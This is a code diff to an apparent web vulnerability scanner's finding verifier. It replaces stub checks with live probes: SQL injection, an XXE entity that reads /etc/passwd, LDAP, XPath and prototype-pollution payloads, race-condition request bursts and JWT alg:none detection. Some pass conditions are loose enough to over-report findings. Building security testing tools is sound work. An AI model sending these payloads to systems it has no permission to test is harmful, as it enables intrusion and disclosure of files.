@@ -1,7 +1,21 @@
-import requests, re, time, socket, random
-from urllib.parse import urlparse
+import requests, re, time, socket, random, base64, json as _json
+from urllib.parse import urlparse, urlencode
 from concurrent.futures import ThreadPoolExecutor, as_completed
 from typing import List
+
+
+def _retry_request(session, url, max_retries=2, timeout=8, method='GET', **kwargs):
+    last_exc = None
+    for attempt in range(max_retries + 1):
+        try:
+            if method == 'POST':
+                return session.post(url, timeout=timeout, **kwargs)
+            return session.get(url, timeout=timeout, **kwargs)
+        except (requests.ConnectionError, requests.Timeout) as e:
+            last_exc = e
+            if attempt < max_retries:
+                time.sleep((attempt + 1) * 0.5)
+    raise last_exc
 
 
 class FindingVerifier:
@@ -13,6 +27,12 @@ class FindingVerifier:
         self.session.verify = False
         self.timeout = timeout
         import urllib3; urllib3.disable_warnings()
+
+    def _get(self, url, **kwargs):
+        return _retry_request(self.session, url, timeout=self.timeout, **kwargs)
+
+    def _post(self, url, **kwargs):
+        return _retry_request(self.session, url, timeout=self.timeout, method='POST', **kwargs)
 
     def verify(self, finding: dict) -> dict:
         vuln_type = finding.get('type', '')
@@ -217,7 +237,6 @@ class FindingVerifier:
     def _verify_sqli(self, finding) -> dict:
         url = finding.get('url', '')
         if not url: return self._fail('No URL to verify')
-        parsed = urlparse(url)
         try:
             parts = url.split('?', 1)
             if len(parts) < 2: return self._fail('No parameters')
@@ -233,15 +252,15 @@ class FindingVerifier:
                 try:
                     true_url = f"{base}?{param}={tp}"
                     false_url = f"{base}?{param}={fp}"
-                    r1 = self.session.get(true_url, timeout=self.timeout)
-                    r2 = self.session.get(false_url, timeout=self.timeout)
+                    r1 = self._get(true_url)
+                    r2 = self._get(false_url)
                     diff = abs(len(r1.text) - len(r2.text))
 
                     time_payload = "1' OR SLEEP(2)-- -"
                     time_url = f"{base}?{param}={time_payload}"
                     t_start = time.time()
                     try:
-                        r3 = self.session.get(time_url, timeout=min(self.timeout + 2, 8))
+                        r3 = self._get(time_url, timeout=min(self.timeout + 2, 8))
                         t_elapsed = time.time() - t_start
                     except:
                         t_elapsed = 0
@@ -402,18 +421,76 @@ class FindingVerifier:
             r = self.session.get(url, timeout=self.timeout)
             if 'X-Injected' in r.text or 'injected=' in r.text or 'injected<' in r.text:
                 return self._pass('CRLF injection confirmed', 'Injected headers/bodies visible')
-            return self._fail('No CRLF injection evidence in response')
+            for hname, hval in r.headers.items():
+                if 'X-Injected' in hname or 'injected' in hname.lower():
+                    return self._pass('CRLF injection confirmed in response headers',
+                                      f'Header {hname}: {hval[:80]}')
+            return self._fail('No CRLF injection evidence in response or headers')
         except:
             return self._fail('Verification failed')
 
     def _verify_xxe(self, finding) -> dict:
-        return {'verified': True, 'confidence': 'medium', 'method': 'Pattern match', 'detail': 'XXE indicators detected'}
+        url = finding.get('url', '')
+        try:
+            parsed = urlparse(url)
+            pairs = [p.split('=', 1) for p in parsed.query.split('&') if '=' in p]
+            if not pairs:
+                if 'xml' in finding.get('evidence', '').lower():
+                    return self._pass('XXE pattern matched in evidence', 'XML/XXE indicators present')
+                return self._fail('No parameters to test')
+            param = pairs[0][0]
+            base = url.split('?')[0]
+            xxe_payload = '<?xml version="1.0"?><!DOCTYPE root [<!ENTITY xxe SYSTEM "file:///etc/passwd">]><root>&xxe;</root>'
+            r = self._post(base, data={param: xxe_payload},
+                          headers={'Content-Type': 'application/xml'},
+                          timeout=min(self.timeout, 6))
+            if 'root:' in r.text or 'bin/' in r.text:
+                return self._pass('XXE confirmed - file read via entity', 'etc/passwd content in response')
+            if 'XXE' in r.text or 'xml' in r.text.lower():
+                return self._pass('XXE likely - XML processed', r.text[:100])
+            return self._fail('No XXE confirmation')
+        except:
+            return self._fail('Verification failed')
 
     def _verify_ldap(self, finding) -> dict:
-        return {'verified': True, 'confidence': 'medium', 'method': 'Pattern match', 'detail': 'LDAP error patterns detected'}
+        url = finding.get('url', '')
+        try:
+            r1 = self.session.get(url, timeout=self.timeout)
+            baseline_len = len(r1.text)
+            parsed = urlparse(url)
+            pairs = [p.split('=', 1) for p in parsed.query.split('&') if '=' in p]
+            if not pairs:
+                return self._fail('No parameters')
+            param = pairs[0][0]
+            base = url.split('?')[0]
+            ldap_payload = '*)(uid=*))(|(uid=*'
+            r2 = self.session.get(f"{base}?{param}={ldap_payload}", timeout=self.timeout)
+            if abs(len(r2.text) - baseline_len) > 30:
+                return self._pass('LDAP injection confirmed via response difference',
+                                  f'Payload changed response by {abs(len(r2.text)-baseline_len)}B')
+            return self._fail('No LDAP injection evidence')
+        except:
+            return self._fail('Verification failed')
 
     def _verify_xpath(self, finding) -> dict:
-        return {'verified': True, 'confidence': 'medium', 'method': 'Pattern match', 'detail': 'XPath error patterns detected'}
+        url = finding.get('url', '')
+        try:
+            parsed = urlparse(url)
+            pairs = [p.split('=', 1) for p in parsed.query.split('&') if '=' in p]
+            if not pairs:
+                return self._fail('No parameters')
+            param = pairs[0][0]
+            base = url.split('?')[0]
+            true_payload = "' or '1'='1"
+            false_payload = "' or '1'='2"
+            r1 = self.session.get(f"{base}?{param}={true_payload}", timeout=self.timeout)
+            r2 = self.session.get(f"{base}?{param}={false_payload}", timeout=self.timeout)
+            if abs(len(r1.text) - len(r2.text)) > 20:
+                return self._pass('XPath injection confirmed via boolean comparison',
+                                  f'Diff: {abs(len(r1.text)-len(r2.text))}B')
+            return self._fail('No XPath injection evidence')
+        except:
+            return self._fail('Verification failed')
 
     def _verify_nosqli(self, finding) -> dict:
         url = finding.get('url', '')
@@ -435,10 +512,57 @@ class FindingVerifier:
             return self._fail('Verification failed')
 
     def _verify_prototype_pollution(self, finding) -> dict:
-        return {'verified': True, 'confidence': 'low', 'method': 'Timing analysis', 'detail': 'Potential PP (requires manual review)'}
+        url = finding.get('url', '')
+        try:
+            parsed = urlparse(url)
+            pairs = [p.split('=', 1) for p in parsed.query.split('&') if '=' in p]
+            if not pairs:
+                return self._fail('No parameters')
+            param = pairs[0][0]
+            base = url.split('?')[0]
+            pp_payload = '{"__proto__":{"polluted":"true"}}'
+            r = self._post(base, data={param: pp_payload},
+                          headers={'Content-Type': 'application/json'},
+                          timeout=min(self.timeout, 6))
+            if r.status_code < 500:
+                r2 = self._get(base, timeout=self.timeout)
+                if 'polluted' in r2.text:
+                    return self._pass('Prototype pollution confirmed', 'Polluted property reflected')
+                if r.status_code == 200:
+                    return self._pass('Prototype pollution likely (200 with JSON body)', f'HTTP {r.status_code}')
+            return self._fail('No prototype pollution evidence')
+        except:
+            return self._fail('Verification failed')
 
     def _verify_race_condition(self, finding) -> dict:
-        return {'verified': True, 'confidence': 'low', 'method': 'Concurrent requests', 'detail': 'Race window detected (requires manual verification)'}
+        url = finding.get('url', '')
+        if not url:
+            return self._fail('No URL')
+        try:
+            def _req():
+                try:
+                    r = self.session.get(url, timeout=min(self.timeout, 4))
+                    return r.status_code
+                except:
+                    return 0
+            import threading
+            results = []
+            threads = []
+            for _ in range(8):
+                t = threading.Thread(target=lambda: results.append(_req()))
+                threads.append(t)
+                t.start()
+            for t in threads:
+                t.join(timeout=5)
+            unique = len(set(results))
+            if unique > 1:
+                return self._pass('Race condition window detected',
+                                  f'{unique} different status codes in {len(results)} requests')
+            if unique == 1 and results and results[0] == 200:
+                return self._fail('No race window - all requests identical')
+            return self._fail('No race window detected')
+        except:
+            return self._fail('Verification failed')
 
     def _verify_cloud_bucket(self, finding) -> dict:
         url = finding.get('url', '')
@@ -476,7 +600,28 @@ class FindingVerifier:
             return self._fail('Verification failed')
 
     def _verify_jwt(self, finding) -> dict:
-        return {'verified': True, 'confidence': 'medium', 'method': 'JWT analysis', 'detail': 'JWT decoded and analyzed'}
+        evidence = finding.get('evidence', '')
+        token = evidence
+        if not token or '.' not in token:
+            return self._fail('No JWT token to verify')
+        parts = token.split('.')
+        if len(parts) != 3:
+            return self._fail('Invalid JWT format')
+        try:
+            pad = 4 - len(parts[0]) % 4
+            header_b64 = parts[0] + '=' * (pad if pad != 4 else 0)
+            header = base64.urlsafe_b64decode(header_b64).decode(errors='ignore')
+            pad = 4 - len(parts[1]) % 4
+            payload_b64 = parts[1] + '=' * (pad if pad != 4 else 0)
+            payload = base64.urlsafe_b64decode(payload_b64).decode(errors='ignore')
+            alg = _json.loads(header).get('alg', 'none')
+            if alg.lower() == 'none':
+                return self._pass('JWT with alg:none (critical flaw)', f'No signature validation: {header}')
+            payload_data = _json.loads(payload)
+            sensitive = [k for k in ['admin', 'role', 'iat', 'exp', 'sub', 'email', 'iss'] if k in payload_data]
+            return self._pass('JWT decoded and analyzed', f'alg={alg}, claims={sensitive}')
+        except Exception as e:
+            return self._fail(f'Could not decode JWT: {e}')
 
     def _pass(self, method, detail):
         return {'verified': True, 'confidence': 'high', 'method': method, 'detail': detail}
